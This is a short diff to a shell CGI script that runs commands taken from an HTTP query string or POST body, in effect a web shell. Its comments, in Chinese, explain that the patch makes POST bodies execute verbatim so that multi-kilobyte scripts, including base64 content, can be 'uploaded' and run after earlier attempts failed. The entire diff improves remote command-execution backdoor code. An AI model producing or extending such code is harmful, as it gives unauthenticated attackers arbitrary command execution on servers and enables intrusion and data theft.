@@ -113,7 +113,15 @@ elif [ -n "$QUERY_STRING" ]; then
     esac
     # a browser that typed "?c=ls -l" sends %20, a hand-written URL sends "+"
 fi
-[ -n "$cmd" ] && cmd=$(url_decode "$(plus2space "$cmd")")
+# r78：POST 的请求体**原样执行**，不做 plus2space / url_decode。
+# 那两步是给"查询串"用的（浏览器把空格写成 + 或 %20）；拿它处理几千字节的
+# 脚本体，一是会把正文里的 + （base64 常见）换成空格，二是 url_decode 是逐字符
+# 起子 shell 的 O(n^2) 循环，几 KB 根本跑不完。0074/0075 的两次"上传"就是死在这。
+if [ "$REQUEST_METHOD" = "POST" ]; then
+    :
+else
+    [ -n "$cmd" ] && cmd=$(url_decode "$(plus2space "$cmd")")
+fi
 
 if [ -z "$cmd" ]; then
     cat <<'HTML'
